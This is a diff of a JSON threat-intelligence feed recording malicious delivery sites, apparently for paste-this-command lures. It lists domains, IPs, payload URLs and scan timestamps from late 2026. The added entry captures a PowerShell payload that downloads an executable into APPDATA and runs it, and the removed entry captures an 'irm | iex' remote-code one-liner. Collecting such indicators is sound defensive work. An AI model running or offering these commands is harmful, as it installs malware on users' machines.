@@ -1,5 +1,29 @@
 [
   {
+    "UrlDomain": "admwifi.datavalet.io",
+    "DeliveryUrl": [
+      "woodland-furniture.com"
+    ],
+    "PayloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "IP": [
+      "184.107.91.185"
+    ],
+    "Related": [
+      {
+        "Value": "iture.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
+    "ResolvedDownloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "ReportId": "cmx6z7bhr0dnl0oml6ifg6cl5",
+    "ScannedAt": "2026-12-03T03:09:12.132000+00:00"
+  },
+  {
     "UrlDomain": "www.maruthiclient.shipcube.com",
     "DeliveryUrl": [
       "vendor-application.com",
@@ -7738,24 +7762,5 @@
     ],
     "ReportId": "cmx1axp5l09zu0omlgg924jx0",
     "ScannedAt": "2026-11-29T03:51:01.577000+00:00"
-  },
-  {
-    "UrlDomain": "technology-links.com",
-    "DeliveryUrl": [
-      "fauilinga.icu"
-    ],
-    "PayloadUrl": [
-      "https://fauilinga.icu/tf68DX90Kj_yHzWT=faa14d105ca89183"
-    ],
-    "IP": [
-      "101.50.107.196"
-    ],
-    "Related": [],
-    "Payload": "irm 'https://fauilinga[.]icu/tf68DX90Kj_yHzWT=faa14d105ca89183' | iex;",
-    "ResolvedDownloadUrl": [
-      "https://fauilinga.icu/tf68DX90Kj_yHzWT=faa14d105ca89183"
-    ],
-    "ReportId": "cmx19np7909le0omlvh9m4rbm",
-    "ScannedAt": "2026-11-29T03:15:15.477000+00:00"
   }
 ]
